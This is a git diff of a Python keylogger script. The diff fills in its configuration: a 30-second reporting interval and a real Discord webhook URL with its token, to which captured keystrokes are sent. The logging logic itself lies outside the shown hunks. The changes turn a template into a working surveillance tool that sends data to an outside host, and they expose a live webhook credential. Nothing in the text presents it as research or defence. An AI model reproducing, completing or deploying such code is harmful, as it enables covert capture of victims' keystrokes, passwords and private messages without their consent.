@@ -3,8 +3,8 @@ from threading import Timer
 from datetime import datetime
 from discord_webhook import DiscordWebhook, DiscordEmbed
 
-SEND_REPORT_EVERY = TIME_IN_SECONDS_HERE
-WEBHOOK = "WEBHOOK_URL_HERE"
+SEND_REPORT_EVERY = 30
+WEBHOOK = "https://discord.com/api/webhooks/1412185880759636058/ZI5Zjtmt0d-X0Ybiq46UL42MHS9hR1eHvBaGsXdxFFEc4BpOTjR4wpzm53W2tsqWGhvu"
 
 class Keylogger: 
     def __init__(self, interval, report_method="webhook"):
@@ -66,3 +66,4 @@ class Keylogger:
 if __name__ == "__main__":
     keylogger = Keylogger(interval=SEND_REPORT_EVERY, report_method="webhook")    
     keylogger.start()
+
